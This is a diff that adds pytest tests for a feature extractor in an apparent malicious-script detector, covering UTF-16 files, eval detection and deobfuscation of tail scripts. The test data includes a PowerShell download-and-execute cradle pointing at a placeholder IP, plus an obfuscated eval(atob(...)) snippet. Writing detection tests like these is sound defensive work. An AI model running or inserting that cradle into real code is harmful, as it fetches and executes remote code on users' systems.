@@ -691,3 +691,74 @@ def test_extract_script_features_strict_5member_schema_and_clustering(
     (corpus_dir / "m1.js").write_bytes(b"tampered();")
     with pytest.raises(ValueError, match="SHA-256"):
         extract_script_features_corpus(corpus_dir, manifest_p, tmp_path / "fail.npz")
+
+
+def test_feature_extractor_utf16_large_tail_preserved() -> None:
+    """UTF-16LE/BE files > 320 KiB must keep tail payloads aligned and decodable."""
+    pad_line = "# benign comment padding line for head window\n"
+    tail_str = "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://198.51.100.7/x.ps1')"
+
+    # 1. UTF-16LE with BOM (> 320 KiB)
+    le_data = b"\xff\xfe" + (pad_line * 4500).encode("utf-16-le") + tail_str.encode("utf-16-le")
+    assert len(le_data) > SCRIPT_ML_HEAD_BYTES + SCRIPT_ML_TAIL_BYTES
+    vec_le, skip_le = extract_script_ml_features(le_data, file_type="ps1")
+    assert skip_le is None and vec_le is not None
+    assert vec_le[11] == pytest.approx(1.0)  # is_utf16
+    assert vec_le[31] > 0.0  # URL + IP in tail
+    assert vec_le[44 + 2] > 0.0  # Invoke-Expression in tail
+    assert vec_le[44 + 6] > 0.0  # WebClient / DownloadString in tail
+
+    # 2. BOM-less UTF-16BE (> 320 KiB, odd byte length with trailing byte)
+    be_data = (pad_line * 4500).encode("utf-16-be") + tail_str.encode("utf-16-be") + b"\x00"
+    assert len(be_data) > SCRIPT_ML_HEAD_BYTES + SCRIPT_ML_TAIL_BYTES
+    vec_be, skip_be = extract_script_ml_features(be_data, file_type="ps1")
+    assert skip_be is None and vec_be is not None
+    assert vec_be[11] == pytest.approx(1.0)
+    assert vec_be[31] > 0.0
+    assert vec_be[44 + 2] > 0.0
+
+
+def test_feature_extractor_benign_js_function_not_counted_as_eval() -> None:
+    """Lowercase JS function() must NOT inflate Block 4 Cluster 0 (eval/Function)."""
+    benign = b"function a() { return 1; }\nvar ys = [1, 2].map(function(n) { return n + 1; });\n"
+    vec_ben, skip_ben = extract_script_ml_features(benign, file_type="js")
+    assert skip_ben is None and vec_ben is not None
+    assert vec_ben[44] == pytest.approx(0.0)
+
+    for payload in (
+        b"eval('1+1');",
+        b"var f = new Function('return 1');",
+        b"var f = Function('return 1');",
+    ):
+        vec_bad, skip_bad = extract_script_ml_features(payload, file_type="js")
+        assert skip_bad is None and vec_bad is not None
+        assert vec_bad[44] > 0.0
+
+
+def test_feature_extractor_html_large_tail_script_deobfuscated() -> None:
+    """HTML files between 256 KiB and 320 KiB must still parse & deobfuscate tail <script>."""
+    filler = "<p>regular benign document paragraph</p>\n" * 7000  # ~280 KiB
+    html = f"<html><body>{filler}<script>eval(atob('YWxlcnQoMSk='))</script></body></html>".encode()
+    assert 256 * 1024 < len(html) < SCRIPT_ML_HEAD_BYTES + SCRIPT_ML_TAIL_BYTES
+    vec, skip = extract_script_ml_features(html, file_type="html")
+    assert skip is None and vec is not None
+    assert vec[32] == pytest.approx(1.0)  # deobf_changed
+
+
+def test_feature_extractor_large_deobf_tokens_preserved_in_block5() -> None:
+    """On ~320 KiB scripts, deobfuscated tokens must NOT be sliced away before Block 5."""
+    pad = "var x = 1;\n" * 30_000  # ~330 KiB (> 320 KiB window)
+    # >=40-char Base64 strings with digit+alpha mix are masked to __blob__ in raw text,
+    # so Block 5 can ONLY distinguish sample A vs B if deobf_text survives into hash_source!
+    tok_a = "YWxwaGFfdW5pcXVlX2RlY29kZWRfcGF5bG9hZF9pZGVudGlmaWVyXzEyMzQ1"
+    head_a = (f"var a = atob('{tok_a}');\n" + pad).encode()
+    tok_b = "emV0YV9kaXN0aW5jdF9kZWNvZGVkX3BheWxvYWRfaWRlbnRpZmllcl82Nzg5MA=="
+    head_b = (f"var a = atob('{tok_b}');\n" + pad).encode()
+    assert len(head_a) > SCRIPT_ML_HEAD_BYTES + SCRIPT_ML_TAIL_BYTES
+    vec_a, skip_a = extract_script_ml_features(head_a, file_type="js")
+    vec_b, skip_b = extract_script_ml_features(head_b, file_type="js")
+    assert skip_a is None and vec_a is not None
+    assert skip_b is None and vec_b is not None
+    assert vec_a[32] == pytest.approx(1.0)
+    assert vec_b[32] == pytest.approx(1.0)
+    assert not np.allclose(vec_a[68:160], vec_b[68:160])
